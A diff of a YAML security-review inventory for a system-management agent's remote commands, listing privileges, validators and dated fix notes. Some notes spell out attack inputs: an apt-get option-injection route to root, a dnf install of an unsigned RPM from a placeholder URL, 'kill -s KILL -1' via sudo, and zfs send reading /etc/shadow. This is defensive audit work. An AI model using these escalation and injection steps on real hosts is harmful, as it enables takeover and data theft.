+        _sequence_refusal): a wait interval must be a number above 0 and at most an hour, timeouts 1
+        s to a day, all checked before the first step. Tests: tests/test_command_sequence.py.'
+    - severity: low
+      where: src/sysmanage_agent/operations/generic_deployment.py:GenericDeployment.execute_command_sequence
+      note: 'FIXED 2026-12-17: operations/sequence_bounds.py: at most 500 steps, step timeouts 1 s
+        to a day; progress_type sends only command_sequence_progress or
+        child_host_creation_progress, never another type the server names.'
+  execute_script:
+    can_do: 'Runs a server-supplied script body under bash/sh/zsh/ksh, PowerShell (-ExecutionPolicy
+      Bypass) or cmd: translated into a deploy plan (write a 0700 temp file, run the interpreter
+      on it, rm it) and run through apply_deployment_plan; result sent as a separate script_execution_result
+      message.'
+    runs_as: agent user on deb/rpm/SUSE/Arch/FreeBSD/NetBSD (plan commands carry no sudo flag,
+      so the interpreter is not elevated; the script itself may call sudo -n for allowlisted
+      tools); root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/operations/script_approval.py:check_script
+    - src/sysmanage_agent/operations/script_operations.py:ScriptOperations.execute_script
+      (timeout capped at script_execution.max_timeout, default 3600)
+    - src/sysmanage_agent/core/agent_utils.py:MessageProcessor._check_execution_uuid_processed
+      (duplicate execution_uuid refused)
+    deliberate_rce: true
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/script_operations.py:ScriptOperations.execute_script
+      note: 'FIXED 2026-12-17: operations/script_operations.py:ScriptOperations.execute_script
+        calls script_approval.check_script, which refuses while script_execution.enabled is off
+        (fails closed).'
+    - severity: medium
+      where: src/sysmanage_agent/operations/script_approval.py:check_script
+      note: '28.3: the agent has nothing to verify an approval id against (no approval record or
+        approval signature reaches it); in signed mode the id is covered by the command''s
+        signature, so only the server can set it. Was: With require_approval: true the only check is
+        that parameters.approval_id is truthy; the id is not verified against anything (no
+        signature, no lookup), so any non-empty string satisfies the approval gate.'
+    - severity: low
+      where: src/sysmanage_agent/core/agent_utils.py:MessageProcessor.handle_command
+      note: 'FIXED 2026-12-17: agent_utils.py:MessageProcessor.handle_command logs the command
+        type and parameter names only (utils/log_redaction.py:describe_parameters; values only
+        for a short allow-list such as shell_type and script_name), every log handler redacts
+        secret-named pairs and PEM blocks (log_redaction.RedactingFilter, attached in main.py:setup_logging),
+        and diagnostics bundles are redacted. Was: full parameters at INFO, so script_content
+        landed in the agent log and in diagnostics.'
+    - severity: low
+      where: src/sysmanage_agent/operations/script_operations.py:posix_shell
+      note: 'FIXED 2026-12-17: operations/script_operations.py:_script_refusal allows only the
+        server''s SUPPORTED_SHELLS (bash, zsh, sh, ksh, powershell, cmd).'
+    - severity: low
+      where: src/sysmanage_agent/operations/script_operations.py:ScriptOperations.execute_script
+      note: 'FIXED 2026-12-17: operations/script_operations.py:_script_refusal: a timeout that is
+        not a number from 1 s to a day, or a script over 1 MiB, is a refusal result before any plan
+        is built, never an exception.'
+    - severity: low
+      where: sysmanage/backend/api/scripts/routes_executions.py:execute_script
+      note: 'FIXED 2026-12-17: sysmanage/backend/api/scripts/routes_executions.py:execute_script
+        now queues create_command_message(CommandType.EXECUTE_SCRIPT, {...}). Confirmed by reading:
+        outbound_processor.send_command_to_agent sends the queued dict as-is, so the bare dict had
+        no message_type and the agent dropped it. Test:
+        sysmanage/tests/test_script_approval_server.py.'
+  execute_shell:
+    can_do: Run any server-supplied command string through /bin/sh (cmd.exe on Windows) in
+      any server-chosen working directory and return its full stdout/stderr.
+    runs_as: agent process user (sysmanage-agent on deb/rpm/SUSE/Arch/FreeBSD/NetBSD, effectively
+      root because the same user may run sudo -n apt-get *, dnf *, systemctl restart * etc.);
+      root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates: nothing
+    deliberate_rce: true
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/system_control.py:SystemControl.execute_shell_command
+      note: 'FIXED 2026-12-17: core/agent_utils.py:MessageProcessor._handle_execute_shell calls
+        script_approval.check_script (script_execution.enabled, and approval on hosts that require
+        it) before execute_shell_command.'
+    - severity: high
+      where: src/sysmanage_agent/operations/system_control.py:SystemControl.execute_shell_command
+      note: '28.3: execute_shell is a shell by design, and the breadth of the sudoers package
+        rules is the sudoers model; not built. Was: asyncio.create_subprocess_shell(command) with
+        the raw server string: shell metacharacters by design. On sudo builds the sudoers grants
+        /usr/bin/apt-get *, /usr/bin/dnf * etc. with any arguments
+        (installer/ubuntu/sysmanage-agent.sudoers, installer/centos/sysmanage-agent.sudoers), so an
+        unprivileged shell command is one step from root (apt-get -o
+        APT::Update::Pre-Invoke::=...).'
+    - severity: low
+      where: src/sysmanage_agent/operations/system_control.py:SystemControl.execute_shell_command
+      note: 'FIXED 2026-12-17: operations/shell_bounds.py (from
+        SystemControl.execute_shell_command): timeout a number from 1 s to a day (else refused
+        before the shell starts), working_directory an existing absolute directory (the shell can cd
+        anywhere, so no jail), stdout and stderr each kept to 16 MiB with the rest drained
+        (output_truncated).'
+    - severity: low
+      where: src/sysmanage_agent/operations/system_control.py:SystemControl.execute_shell_command
+      note: 'FIXED 2026-12-17: SystemControl.execute_shell_command: the timeout error no longer
+        echoes the command. The INFO parameter log is the logging work''s note.'
+  fips_disable:
+    can_do: Turn off FIPS mode by the same methods as fips_enable (pro disable fips, fips-mode-setup
+      --disable, crypto policy DEFAULT + grubby --remove-args, grub edit, registry value 0).
+    runs_as: agent user; root via sudo rules (pro, fips-mode-setup, update-crypto-policies,
+      grubby, grub2-mkconfig); /etc/default/grub edit via sysmanage-agent-helper (op grub_fips)
+      where the helper exists; root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/operations/fips_switch.py:command_for
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/fips_switch.py:command_for
+      note: 'Same as fips_enable: fixed commands from an allow-listed method; lowering a compliance
+        control needs no local confirmation.'
+  fips_enable:
+    can_do: Turn on FIPS mode (pro enable fips, fips-mode-setup, update-crypto-policies +
+      grubby, SLES pattern + /etc/default/grub + grub2-mkconfig, or the Windows FipsAlgorithmPolicy
+      registry value); reboot required.
+    runs_as: agent user; root via sudo rules (pro, fips-mode-setup, update-crypto-policies,
+      grubby, zypper, grub2-mkconfig); /etc/default/grub edit via sysmanage-agent-helper (op
+      grub_fips) where the helper exists; root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/operations/fips_switch.py:command_for
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/fips_switch.py:command_for
+      note: method is an allow-list (ubuntu-pro, rhel family, windows) and commands are fixed,
+        but method is not cross-checked against the host OS. Without the helper the SLES path
+        stages the new grub file with tempfile.mkstemp in the default temp dir and copies
+        it as root with install.
+  generic_command:
+    can_do: 'Wrapper only: unwraps parameters.command_type + parameters.parameters and re-dispatches
+      to ANY entry of the command table (including execute_shell, execute_script, apply_deployment_plan,
+      child-host creation), recursively up to MAX_COMMAND_NESTING=4. It adds no checks of
+      its own beyond the depth limit and forcing parameters to a dict, and it removes the
+      outer-type special cases handle_command applies (see notes).'
+    runs_as: whatever the nested handler runs as
+    validates:
+    - src/sysmanage_agent/core/agent_utils.py:MessageProcessor._dispatch_command (depth >=
+      4 refused, nested parameters coerced to dict, missing nested type refused)
+    - installer/common/agent-helper-plan:command_of (helper unwraps exactly one generic_command
+      level for signed plan steps/files)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/core/agent_utils.py:MessageProcessor.handle_command
+      note: 'Outer-type special cases are lost when wrapped: _message_id is injected only
+        when the OUTER type is apply_deployment_plan/run_malware_scan (a wrapped plan gets
+        no in-flight journal), and a wrapped execute_script sends both a script_execution_result
+        and a command_result.'
+    - severity: low
+      where: src/sysmanage_agent/core/agent_utils.py:MessageProcessor._dispatch_command
+      note: Nesting up to 4 levels (generic_command inside generic_command) is accepted although
+        the server sends one level and the root helper's command_of unwraps exactly one; deeper-wrapped
+        plans then fail at the helper rather than at the dispatcher.
+    - severity: low
+      where: src/sysmanage_agent/core/agent_utils.py:MessageProcessor._dispatch_command
+      note: 'No allow-list on the nested type. Commands the agent itself advertises as suppressed
+        (capability_probes.detect_suppressed: SANDBOX_BLOCKED_COMMANDS, privileged commands
+        on a no-privilege host) are still dispatched; suppression is advertisement only, for
+        wrapped and unwrapped commands alike.'
+    - severity: low
+      where: src/sysmanage_agent/core/agent_utils.py:MessageProcessor._dispatch_command
+      note: 'FIXED 2026-12-17: agent_utils.py:MessageProcessor._dispatch_command logs the nested
+        type and parameter names only (log_redaction.describe_parameters). Was: nested parameters
+        logged again (DEBUG, f-string) on top of the INFO log of all parameters in handle_command,
+        so secrets carried by the wrapped command were written twice.'
+  get_capabilities:
+    can_do: Reports which commands this build can route and which are suppressed, plus host
+      properties, privilege mode and release-upgrade info (read-only, executable lookups and
+      file reads only).
+    runs_as: agent user (no elevation); root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  get_service_status:
+    can_do: Reads the running state of a server-supplied list of services (systemctl is-active,
+      rc-service status, launchctl print, sc query, service onestatus, rcctl check, /etc/rc.d/<svc>
+      onestatus).
+    runs_as: agent user, never elevated (status reads); root on Alpine/OpenBSD/macOS; SYSTEM
+      on Windows
+    validates:
+    - src/sysmanage_agent/core/agent_utils.py:MessageProcessor._handle_get_service_status
+      (non-empty list; is_running_privileged)
+    - 'src/sysmanage_agent/core/service_manager.py:service_status (BSDs: bsd_service_control.valid_service)'
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/core/service_manager.py:status_argv
+      note: Linux/macOS/Windows service names are not validated and reach systemctl/rc-service/launchctl/sc
+        as one argument without '--'; read-only, but an option-shaped name is parsed as an
+        option. On NetBSD the validated name selects and executes /etc/rc.d/<svc> onestatus
+        as the agent user (or root).
+    - severity: low
+      where: src/sysmanage_agent/core/agent_utils.py:MessageProcessor._handle_get_service_status
+      note: Unbounded services list, each a 10 s subprocess run sequentially in the handler.
+  get_system_info:
+    can_do: Re-collect and send OS version, hardware (plus hardware health), antivirus, commercial
+      antivirus and Graylog status, then a heartbeat; parameters are dropped by the lambda.
+    runs_as: agent process user; collectors may call allow-listed read tools via sudo -n (smartctl,
+      ipmitool); root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  initialize_bhyve:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  initialize_kvm:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  initialize_lxd:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  initialize_vmm:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  install_gpg_key:
+    can_do: Imports a server-supplied armored OpenPGP key into a named user's keyring or the
+      host (root) keyring and checks the named fingerprint is present.
+    runs_as: root via sysmanage-agent-helper (op gpg_import; gpg run as the named user, or
+      as root for the host keyring) on sudo-mode hosts; on Alpine/OpenBSD/macOS gpg runs as
+      root for the host keyring or drops to the named user's uid/gid; SYSTEM on Windows (current
+      keyring, target user ignored)
+    validates:
+    - installer/common/agent-helper:op_gpg_import (fingerprint 40/64 hex, public key block
+      only, no sec/ssb records, fingerprint must be in the block, max_key_bytes)
+    - installer/common/agent-helper:key_owner (user name regex, min_uid 1000, deny_users root,
+      home owned by user)
+    - src/sysmanage_agent/operations/gpg_operations.py:GpgOperations._prepare_target (target
+      user must exist)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/gpg_operations.py:GpgOperations._import_armored_via_tempfile
+      note: 'FIXED 2026-12-17: operations/gpg_checks.py via GpgOperations._direct_refusal and
+        _shown_key_refusal: the helper''s rules on the direct path (40/64 hex fingerprint; one
+        armored PUBLIC block of at most 256 KiB; gpg --import-options show-only must show no
+        sec/ssb, exactly one primary key, and the named fingerprint) before --import.'
+    - severity: low
+      where: src/sysmanage_agent/core/agent_utils.py:MessageProcessor.handle_command
+      note: 'FIXED 2026-12-17: agent_utils.py:MessageProcessor.handle_command logs parameter
+        names only (utils/log_redaction.py), every log handler cuts PEM / armored blocks and
+        secret-named pairs (log_redaction.RedactingFilter), and diagnostics bundles are redacted.
+        Was: armored_key (possibly private key material) logged at INFO with all parameters,
+        contradicting gpg_operations'' ''NEVER logged'' guarantee, then shipped by collect_diagnostics.'
+    - severity: low
+      where: src/sysmanage_agent/operations/gpg_operations.py:GpgOperations._fingerprint_present
+      note: 'FIXED 2026-12-17: gpg_checks.fingerprint (40/64 hex, \Z) and ''--'' before the
+        fingerprint in every gpg argv.'
+    - severity: low
+      where: src/sysmanage_agent/operations/gpg_operations.py:GpgOperations._prepare_target
+      note: 'FIXED 2026-12-17: gpg_checks.target_user_refusal: never root or toor, never a uid
+        below 1000 (500 on macOS), as the helper''s gpg.min_uid / deny_users defaults.'
+    - severity: low
+      where: installer/common/agent-helper:op_gpg_import
+      note: '28.3: requiring a signed envelope for the helper''s gpg ops is the signature model,
+        not built. Was: The helper''s gpg ops need no server-signed envelope, so the agent user
+        alone can add public keys to root''s keyring or any uid>=1000 user''s keyring.'
+  install_package:
+    can_do: Install one server-named package with a server-named package manager (apt, dnf,
+      yum, zypper, pacman, apk, snap, pkg, pkg_add, pkgin, brew, winget, choco).
+    runs_as: agent user; root via sudo rule (apt/apt-get *, dnf *, yum *, zypper, pacman,
+      pkg, pkgin); snap via sysmanage-agent-helper (op snap_install) where the helper exists;
+      brew as the Homebrew owner; root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/operations/package_name_guard.py:package_name_problem
+    - src/sysmanage_agent/collection/update_detection.py:UpdateDetector.install_package
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/package_operations.py:PackageOperations.install_package
+      note: 'FIXED 2026-12-17: PackageOperations.install_package and
+        UpdateDetector.install_package both call package_name_problem (no leading ''-'', ''.'' or
+        ''/'', no ''..''), and the installers pass ''--'' (apt, dnf, yum, zypper, FreeBSD pkg). No
+        package_name_problem() check on this path (install_packages and uninstall_packages have
+        one); package_name goes straight into
+        collection/update_detection_linux.py:_install_with_apt/_install_with_dnf/... and
+        update_detection_bsd.py:_install_with_pkg as a root argv item with no ''--'', so a name like
+        ''-o...'', ''--setopt=...'' or ''--config=...'' is read as an option by the package
+        manager.'
+    - severity: low
+      where: src/sysmanage_agent/collection/update_detection_linux.py:UpdateDetector._install_with_dnf
+      note: 'FIXED 2026-12-17: package_name_guard.py refuses URLs (_URL), package files
+        (_PACKAGE_FILE: .rpm, .deb, .apk, ...) and a ''/'' for managers whose names never have one.
+        dnf, yum and zypper accept a URL or local path as a package; ''dnf install -y
+        https://host/x.rpm'' installs an unsigned RPM as root (local packages skip gpgcheck by
+        default). Even the package_name_guard regex used elsewhere allows '':'' and ''/'', so
+        ''https://host/x.rpm'' passes it too (see install_packages).'
+    - severity: low
+      where: src/sysmanage_agent/collection/update_detection.py:UpdateDetector.install_package
+      note: 'FIXED 2026-12-17: collection/update_detection.py:INSTALL_MANAGERS allow-list is
+        checked before getattr(''_install_with_'' + manager). Which packages may be installed is the
+        feature itself (not limited). package_manager from the server picks a method by
+        getattr(self.detector, ''_install_with_'' + package_manager); no allow-list beyond the
+        method prefix, and no allow-list of which packages may be installed.'
+    - severity: low
+      where: src/sysmanage_agent/collection/update_detection_windows_install.py:WindowsPackageInstallerMixin._install_with_choco
+      note: 'FIXED 2026-12-17: package_name_problem refuses a leading ''-'' before choco sees the
+        name (UpdateDetector.install_package checks every manager). choco install <name> -y with the
+        name unchecked: a name starting with ''-'' (for example --source=...) is a choco option, run
+        as SYSTEM.'
+  install_packages:
+    can_do: Install a server-supplied list of packages, grouped by server-supplied package
+      manager, and record the request in the agent DB.
+    runs_as: agent user; root via sudo rule (apt-get *, apt *, dnf *, yum *, zypper, pacman,
+      pkg, pkgin); snap via sysmanage-agent-helper (op snap_install); root on Alpine/OpenBSD/macOS;
+      SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/operations/package_installation_helpers.py:validate_packages
+    - src/sysmanage_agent/operations/package_name_guard.py:package_name_problem
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/package_name_guard.py:package_name_problem
+      note: 'FIXED 2026-12-17: package_name_guard.py refuses URLs, package files and ''/'' outside
+        apt/brew/FreeBSD pkg/pacman/flatpak; anchored \A...\Z (a trailing newline passed). The guard
+        refuses a leading ''-'', ''.'' or ''/'' and ''..'', but allows '':'' and ''/'' inside a
+        name, so ''https://host/x.rpm'' or ''http://host/x.rpm'' passes; dnf/yum/zypper (and OpenBSD
+        pkg_add) then fetch and install that file as root. No allow-list of which packages may be
+        installed.'
+    - severity: low
+      where: src/sysmanage_agent/operations/package_operations.py:PackageOperations._install_packages_with_apt
+      note: 'FIXED 2026-12-17: _install_packages_with_apt runs apt-get install -y -- NAMES;
+        install_packages refuses a list over 2000 entries (package_list_problem). apt-get install -y
+        <names> with no ''--'' before the names (the guard is the only protection against option
+        injection); the package list length is unbounded.'
+    - severity: low
+      where: src/sysmanage_agent/operations/package_installation_helpers.py:group_packages_by_manager
+      note: 'FIXED 2026-12-17: package_list_problem refuses non-object entries before
+        validate_packages; the manager name reaches only INSTALL_MANAGERS methods. package_manager
+        per package is free text from the server (only resolved through _install_with_<name>); a
+        non-dict list entry raises inside validate_packages.'
+  kill_process:
+    can_do: Sends SIGTERM (or SIGKILL with force) to any server-named PID, then re-sends the
+      process list.
+    runs_as: agent user for its own processes; root via sudo rule (kill -s TERM|KILL) for
+      other processes on deb/rpm/SUSE/Arch/FreeBSD/NetBSD; root on Alpine/OpenBSD/macOS (psutil
+      signals directly); SYSTEM on Windows (TerminateProcess)
+    validates:
+    - src/sysmanage_agent/communication/data_collector.py:DataCollector.kill_process (pid
+      must parse as int)
+    - src/sysmanage_agent/collection/process_collection.py:ProcessCollector.kill_process (required
+      expected_name must match the readable live name)
+    - src/sysmanage_agent/collection/process_collection.py:_signal_privileged (pid > 1, only
+      via sudo when elevation needed)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/collection/process_collection.py:ProcessCollector.kill_process
+      note: 'FIXED 2026-12-17: collection/process_collection.py:_protected_pid and _critical_name
+        (from ProcessCollector.kill_process, before any signal on every path): never PID 0 or 1, the
+        agent''s own PID, or on Windows PID 4 and System, smss, csrss, wininit, winlogon, services,
+        lsass. Tests: tests/test_process_collection.py.'
+    - severity: low
+      where: src/sysmanage_agent/collection/process_collection.py:ProcessCollector.kill_process
+      note: 'FIXED 2026-12-17: collection/process_collection.py:_name_missing and _live_name_problem
+        (from ProcessCollector.kill_process): a kill without expected_name, or of a process whose name
+        cannot be read, is refused and nothing is signaled; the server route (backend/api/processes.py:kill_host_process)
+        requires the name (400) and the UI always sends the name it displayed. An older server or UI
+        that sends no name can no longer kill through a new agent. Tests: tests/test_process_collection.py,
+        sysmanage tests/test_processes_kill_route.py, frontend processes.test.ts and ProcessesPanel.test.tsx.
+        Was: expected_name is optional; without it the PID-reuse guard does not run.'
+    - severity: low
+      where: installer/ubuntu/sysmanage-agent.sudoers:kill rule
+      note: '28.3: sudoers syntax cannot narrow ''kill -s TERM *'' to one positive pid; needs a
+        helper op. Was: The sudo rules ''kill -s TERM *'' / ''kill -s KILL *'' (same on
+        FreeBSD/NetBSD) accept any argument, e.g. ''kill -s KILL -1'' as root; the agent only ever
+        passes one positive pid, so the rule is wider than its use.'
+  list_child_hosts:
+    can_do: 'Nothing: stub returns an empty child host list; parameters ignored. (Real listing
+      is ChildHostReporter, not this handler.)'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  list_kvm_networks:
+    can_do: 'Nothing: stub returns an empty network list; parameters ignored.'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  list_third_party_repositories:
+    can_do: Reads and reports third-party package sources (apt sources.list.d, yum.repos.d,
+      zypper lr, apk repositories, pacman.conf, FreeBSD pkg repos, pkgin repositories.conf,
+      brew taps, choco/winget sources); takes no parameters.
+    runs_as: agent user (file reads and fixed shell strings 'zypper lr -u', 'choco source
+      list', 'winget source list', 'brew tap'; brew run as its owner via 'sudo -u' when the
+      agent is root on macOS); SYSTEM on Windows.
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  offsite_cloud_run:
+    can_do: 'check: test an S3 bucket; upload: snapshot and `zfs send` datasets, encrypt,
+      and upload them to a server-named S3/S3-compatible endpoint (and destroy its own older
+      offsite snapshots); restore: download, decrypt and `zfs receive -u` a chain into a server-named
+      dataset, creating its parents.'
+    runs_as: detached runner as the agent user; zfs snapshot/send/receive -u/create -p via
+      sudo rules (`zfs send *`, `zfs receive -u *`, `zfs snapshot *`, `zfs create *`), destroy
+      via the root helper; root directly on root agents; Linux/FreeBSD with ZFS only
+    validates:
+    - src/sysmanage_agent/offsite_cloud/job.py:validate
+    - src/sysmanage_agent/offsite_cloud/datasets.py:valid_dataset
+    - src/sysmanage_agent/offsite_cloud/datasets.py:valid_snapshot
+    - src/sysmanage_agent/offsite_cloud/bandwidth.py:validate
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/offsite_cloud/datasets.py:receive
+      note: 'FIXED 2026-12-17: offsite_cloud/datasets.py:receive adds -x mountpoint, canmount,
+        sharenfs, sharesmb, so a crafted stream cannot mount or share itself over a system path.
+        28.3: target_dataset (any valid name) and zfs create -p of its parents stay the server''s
+        choice (offsite trust model).'
+    - severity: medium
+      where: src/sysmanage_agent/offsite_cloud/job.py:_upload
+      note: '28.3: offsite trust model (which datasets may leave, to which endpoint), not built.
+        Was: storage_path is only checked as absolute (not against the storage paths this host
+        serves, unlike cloud_backup), and `include` may name ANY existing dataset (e.g. rpool/ROOT,
+        home): the server can have whole filesystems sent to an S3 endpoint of its choosing (http://
+        allowed) encrypted with a key it supplies. Data exfiltration path.'
+    - severity: low
+      where: src/sysmanage_agent/offsite_cloud/datasets.py:valid_dataset
+      note: 'FIXED 2026-12-17: offsite_cloud/datasets.py:_DATASET starts with a letter, so a
+        dataset name is never read as an option.'
+    - severity: low
+      where: installer/ubuntu/sysmanage-agent.sudoers:zfs send
+      note: '28.3: sudoers syntax cannot narrow ''zfs send *''; needs a helper op. Was: The sudo
+        rule `zfs send *` lets the agent account read any dataset (including the root filesystem:
+        /etc/shadow, keys) as a stream, i.e. root-level read for the agent account outside this
+        handler.'
+  os_release_upgrade:
+    can_do: Run a full distribution release upgrade (do-release-upgrade, apt full-upgrade
+      after rewriting sources, dnf system-upgrade, leapp, zypper dup/migration, apk, freebsd-update,
+      NetBSD sysupgrade, OpenBSD sysupgrade, macOS/Windows upgrade) and reboot, with a 6 hour
+      timeout.
+    runs_as: agent user; root via sudo rules (do-release-upgrade *, apt-get *, dnf *, leapp
+      *, zypper, freebsd-update, sysupgrade, shutdown); APT sources rewrite via sysmanage-agent-helper
+      (op sources_codename) where the helper exists, else sed as root; root on Alpine/OpenBSD/macOS;
+      SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/operations/release_upgrade.py:command_for
+    - src/sysmanage_agent/operations/release_upgrade.py:host_method
+    - src/sysmanage_agent/operations/release_upgrade.py:_need_version
+    - src/sysmanage_agent/operations/release_upgrade_platforms.py:leapp_problem
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/system_control.py:SystemControl.release_upgrade
+      note: 'FIXED 2026-12-17: release_upgrade.py:_VERSION is \A[A-Za-z0-9][A-Za-z0-9._-]{0,31}\Z
+        (no leading ''-'', no newline, bounded) and the version stays shlex-quoted, so it cannot
+        reach the shell as anything but one word. The command itself is still a fixed shell pipeline
+        (&&, ''yes |'', redirects, $(ls ...)); rewriting it as argv steps needs a lab proof per OS
+        and is left open. The final command is a shell string run by create_subprocess_shell;
+        to_version is checked by _VERSION (^[A-Za-z0-9._-]+$) and shlex-quoted, but the regex allows
+        a leading ''-'', and the version is interpolated into a sed expression (Alpine) and the
+        NetBSD sets URL.'
+    - severity: low
+      where: src/sysmanage_agent/operations/release_upgrade.py:_static_command
+      note: '28.3: trusting new repository signing keys during a Leap/Tumbleweed upgrade is a
+        trust-policy decision (without the flag zypper stops at the new key with no one to answer).
+        openSUSE Leap/Tumbleweed paths pass --gpg-auto-import-keys, so new repository signing keys
+        are trusted without review during the upgrade.'
+    - severity: low
+      where: installer/common/agent-helper-ops:op_sources_codename
+      note: 'FIXED 2026-12-17 (28.2 file-write review): CODENAME was anchored with ''$'', so a
+        new codename with a final newline split every rewritten sources line; now \Z (as are the
+        helper''s other name checks: snap name, channel, service, rc.conf name, repository file
+        names, pool).'
+  package_cleanup:
+    can_do: Plan, or apply, removal of old kernels and unneeded packages (apt, dnf, zypper,
+      pacman, pkg, pkgin, pkg_delete, brew, Windows component store), disabled snap revisions,
+      and optionally package caches.
+    runs_as: agent user; root via sudo rules (apt-get *, dnf *, zypper, pacman, pkg, snap
+      remove *); root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/operations/package_cleanup.py:PackageCleanup.apply (approved names
+      intersected with a fresh local plan)
+    - src/sysmanage_agent/operations/package_cleanup.py:PackageCleanup._simulate
+    - src/sysmanage_agent/operations/package_cleanup.py:protected_abis
+    - src/sysmanage_agent/operations/package_cleanup.py:split_unneeded
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/package_cleanup.py:PackageCleanup.package_cleanup
+      note: Each call starts a new background task with no limit on concurrent runs; approve_plan=true
+        removes the whole fresh plan without a list. Names removed come only from the local
+        plan, the running and newest kernels are always kept, and a simulation refuses extra
+        removals.
+  quarantine_file:
+    can_do: Moves any server-named regular file into a quarantine store (removing it from
+      its original path), recording owner/mode/mtime so it can be restored.
+    runs_as: 'root via sysmanage-agent-helper op ''quarantine'' when the helper is installed
+      (sudo platforms); otherwise in-process: root on Alpine/OpenBSD/macOS, SYSTEM on Windows,
+      agent user on a sudo platform without the helper.'
+    validates:
+    - src/sysmanage_agent/collection/malware_quarantine.py:_check_id
+    - src/sysmanage_agent/collection/malware_quarantine.py:quarantine
+    - installer/common/agent-helper:_check_path
+    - installer/common/agent-helper:open_parent
+    - installer/common/agent-helper:Store.denied
+    - installer/common/agent-helper:_open_target
+    - installer/common/agent-helper:op_quarantine
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: installer/common/agent-helper:op_quarantine
+      note: 'FIXED 2026-12-17: sha256 required and checked on the copied bytes (missing_sha256);
+        a built-in deny floor the rules file can only add to; system paths refused unless
+        the root-owned helper rules set quarantine.allow_system_paths (host opt-in, never
+        from the server); the agent''s own files, its sudoers/doas rules and the helper''s
+        rules always refused; hard links refused; symlinks not followed. 28.3: the op is
+        still not tied to a signed command or to an actual scan finding.'
+    - severity: low
+      where: src/sysmanage_agent/collection/malware_quarantine.py:quarantine
+      note: 'FIXED 2026-12-17 (collection/quarantine_paths.py): absolute normalized path
+        required, same deny floor and host opt-in as the helper, each directory opened
+        without following links and the file never followed, sha256 required and checked
+        on the bytes copied from the opened file, original removed only if its name still
+        points to the copied file (else the copy is undone).'
+  reboot_system:
+    can_do: Reboot the host in one minute after a local readiness check that may first auto-repair
+      the package manager (dpkg --configure -a, apt-get install -f -y, pkg check, apk fix).
+    runs_as: agent user; root via sudo rule (shutdown -r *) and sudo for the repair steps;
+      root on Alpine/OpenBSD/macOS (doas on OpenBSD if not root); SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/collection/boot_safety.py:prepare_for_reboot
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/collection/boot_safety.py:prepare_for_reboot
+      note: A reboot request can trigger an unattended package repair (apt-get install -f
+        -y may install or remove packages) as a side effect. Command string is fixed; no server
+        input.
+  refresh_ca_trust:
+    can_do: Make the OS trust CA certificates a deploy_files just wrote, with this OS's fixed
+      command (update-ca-certificates, update-ca-trust extract, certctl rehash, or per file security
+      add-trusted-cert / certutil -addstore Root). The server sends only the anchor file paths.
+    runs_as: agent user; root via exact sudo rules (update-ca-certificates with no arguments,
+      update-ca-trust extract, certctl rehash); root on Alpine/macOS; SYSTEM on Windows; refused
+      on OpenBSD/NetBSD (no local anchor directory)
+    validates:
+    - src/sysmanage_agent/operations/ca_trust.py:anchor_problem (absolute, normalized, directly
+      in this OS's anchor directory, regular file, no link on the path, name not starting with
+      '-' or '.'; one bad path refuses the whole command)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/ca_trust.py:refresh_ca_trust
+      note: Trusting a CA is a strong action by design, but the anchor must already be a file
+        in the root-owned anchor directory (written by deploy_files); the command and its arguments
+        are fixed per OS and run as argv, so the server cannot choose a program or an option.
